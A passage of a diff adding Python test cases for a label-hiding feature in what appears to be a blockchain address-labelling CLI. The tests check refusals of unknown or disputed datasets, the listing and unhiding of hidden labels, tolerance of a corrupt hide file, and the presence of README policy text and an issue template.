+          labels.lookup(X52) is None and labels.risk_score(X52) == 0)
+    r52 = Runner52()
+    bad52 = r52.invoke(cli52.app, ["labels", "hide", X52, "-d", "no-such52", "-r", "x"])
+    cur52 = r52.invoke(cli52.app, ["labels", "hide", SUBJ, "-d", "known.json", "-r", "x"])
+    lst52 = " ".join(r52.invoke(cli52.app, ["labels", "hidden"]).output.split())
+    un52 = " ".join(r52.invoke(cli52.app, ["labels", "unhide", X52]).output.split())
+    check("CLI: unknown dataset and known.json refused; `hidden` lists; `unhide` restores the label",
+          bad52.exit_code == 1 and cur52.exit_code == 1 and "disputed" in " ".join(cur52.output.split())
+          and "fixture-wrong52" in lst52 and "all wrong" in lst52 and "Removed 2 hide entries" in un52
+          and labels.lookup(X52)["dataset"] == "fixture-wrong52" and bulk52.hidden() == {},
+          bad52.output + cur52.output + lst52 + un52)
+    bulk52.HIDDEN_PATH.write_text("{not json", encoding="utf-8")
+    check("an unreadable hide list hides nothing", labels.lookup(X52)["dataset"] == "fixture-wrong52")
+
+    root52 = pathlib52.Path(cli52.__file__).resolve().parents[2]
+    readme52 = (root52 / "README.md").read_text(encoding="utf-8")
+    tmpl52 = root52 / ".github" / "ISSUE_TEMPLATE" / "wrong-label.yml"
+    check("README has the usage policy and the wrong-label procedure; the issue template exists",
+          "## Usage policy and wrong labels" in readme52 and "labels hide" in readme52
+          and tmpl52.exists() and "counter-evidence" in tmpl52.read_text(encoding="utf-8").lower(), "")
+finally:
+    bulk52.DB_PATH, bulk52.HIDDEN_PATH, chains.transfers, prices.native_price = real52
+    bulk52._reset()
+    bulk52._hidden_cache.clear()
+    labels._KNOWN.clear()
+
 
 print("\n" + "=" * 72)
 print(f"RESULT: {len(PASSED)} passed, {len(FAILED)} failed")
